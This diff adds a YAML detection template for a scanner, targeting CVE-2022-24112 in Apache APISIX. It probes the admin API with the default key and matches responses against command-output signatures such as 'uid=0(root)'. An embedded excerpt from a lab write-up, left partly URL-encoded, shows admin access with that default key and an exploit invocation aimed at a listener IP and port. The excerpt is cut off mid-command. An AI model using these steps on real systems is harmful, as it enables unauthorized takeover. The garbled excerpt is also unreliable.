@@ -1,0 +1,126 @@
+Id:
+VulnIde: 'vuln-Tss-6356'
+Name: 'cve-2022-24112-Apache APISIX batch-requests SSRF 漏洞'
+CVEId: 'cve-2022-24112'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/apisix/admin/routes?api_key=edd1c9f034335f136f87ad84b625c8f1'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】cve-2022-24112-Apache APISIX batch-requests SSRF 漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch3%3EApache APISIX < 2.12.1远程代码执行和Docker实验室%3C/h3%3E
+  %3Cp%3E让我们使用gitclone克隆这个存储库，然后我们可以导航到“apisix-docker/examples”。在这个' docker-compose.yml '文件中，我们已经更改为' Image：apache/apisix：2.12.0-alpine '，因为这个版本存在漏洞，那么让我们使用docker compose来安装。%3C/p%3E
+  %3Cp%3E通过docker-compose快速启动，我们可以通过docker-compose启动所有模块。%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E$ cd example
+  $ docker-compose -p docker-apisix up -d
+  %3C/pre%3E
+  %3Cp%3E让我们使用此命令' docker ps -a '来确保docker镜像已经在后台运行。完成此操作后，我们可以通过简单的“curl”访问API%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E$ curl 'http://127.0.0.1:9080/apisix/admin/routes?api_key=edd1c9f034335f136f87ad84b625c8f1' -i
+  HTTP/1.1 200 OK
+  Date: Sun, 20 Mar 2022 15:49:17 GMT
+  Content-Type: application/json
+  Transfer-Encoding: chunked
+  Connection: keep-alive
+  Server: APISIX/2.12.0
+  Access-Control-Allow-Origin: *
+  Access-Control-Allow-Credentials: true
+  Access-Control-Expose-Headers: *
+  Access-Control-Max-Age: 3600
+  {"count":0,"action":"get","node":{"key":"\/apisix\/routes","nodes":{},"dir":true}}
+  %3C/pre%3E
+  %3Cul%3E
+  %3Cli%3E' poc.py '。利用使用' python3 50829.py http://127.0.0.1:9080/ 172.18.0.1 4444 '%3C/li%3E
+  %3C/ul%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E$ python3 50829.py htt
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-12671）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112671
+  https://github.com/twseptian/cve-2022-24112
+  https://github.com/M4xSec/
+  https://github.com/apache/apisix-docker）%3C/li%3E
+  https://www.exploit-db.com/exploits/50829）%3C/li%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: cve-2022-24112-Apache APISIX batch-requests SSRF 漏洞
+    Description: |
+      【语料描述】cve-2022-24112-Apache APISIX batch-requests SSRF 漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch3%3EApache APISIX < 2.12.1远程代码执行和Docker实验室%3C/h3%3E
+      %3Cp%3E让我们使用gitclone克隆这个存储库，然后我们可以导航到“apisix-docker/examples”。在这个' docker-compose.yml '文件中，我们已经更改为' Image：apache/apisix：2.12.0-alpine '，因为这个版本存在漏洞，那么让我们使用docker compose来安装。%3C/p%3E
+      %3Cp%3E通过docker-compose快速启动，我们可以通过docker-compose启动所有模块。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E$ cd example
+      $ docker-compose -p docker-apisix up -d
+      %3C/pre%3E
+      %3Cp%3E让我们使用此命令' docker ps -a '来确保docker镜像已经在后台运行。完成此操作后，我们可以通过简单的“curl”访问API%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E$ curl 'http://127.0.0.1:9080/apisix/admin/routes?api_key=edd1c9f034335f136f87ad84b625c8f1' -i
+      HTTP/1.1 200 OK
+      Date: Sun, 20 Mar 2022 15:49:17 GMT
+      Content-Type: application/json
+      Transfer-Encoding: chunked
+      Connection: keep-alive
+      Server: APISIX/2.12.0
+      Access-Control-Allow-Origin: *
+      Access-Control-Allow-Credentials: true
+      Access-Control-Expose-Headers: *
+      Access-Control-Max-Age: 3600
+      {"count":0,"action":"get","node":{"key":"\/apisix\/routes","nodes":{},"dir":true}}
+      %3C/pre%3E
+      %3Cul%3E
+      %3Cli%3E' poc.py '。利用使用' python3 50829.py http://127.0.0.1:9080/ 172.18.0.1 4444 '%3C/li%3E
+      %3C/ul%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E$ python3 50829.py htt
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-12671）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-12671)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-12671). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
